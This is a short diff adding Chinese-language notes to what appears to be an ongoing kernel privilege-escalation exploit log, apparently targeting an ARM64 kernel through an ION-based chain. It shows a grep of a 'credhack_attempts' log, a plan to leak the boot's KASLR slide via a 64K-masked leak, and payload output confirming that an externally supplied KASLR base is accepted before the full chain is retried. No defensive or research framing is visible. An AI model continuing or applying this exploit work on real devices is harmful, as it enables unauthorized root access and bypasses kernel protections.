@@ -11674,3 +11674,12 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 【下一步】拿当前 boot 的 slide（64K 粒度）——
   改 gl12 leak 的 mask 为 64K（& ~0xffff）、或自写小程序 perf 采样 + 64K 直方图；
   然后把 IONSTACK_KASLR_BASE = 0xffffff8008080000 + slide 传给 payload 重试全链条。
+
+## A718 附：IONSTACK_KASLR_BASE 确实生效（本轮实测）
+```
+传 IONSTACK_KASLR_BASE=0xffffff8008180000 后 payload 日志：
+[+] p0 profile ... slide_logger=ffffffc002c25ea8 ...          ← p0 profile 在基础址之前打印，不变
+[+] kaslr-external-ok pid=14130 base=ffffff8008180000 slide=0000000000100000 source=IONSTACK_KASLR_BASE
+⇒ payload 接受外部 base 并算出 slide=0x100000。
+（DRY_OFFSETS 模式不读 KASLR_BASE，dry 里还是 link 地址 —— 用 dry 的地址表判断补丁对错时要注意这点。）
+```
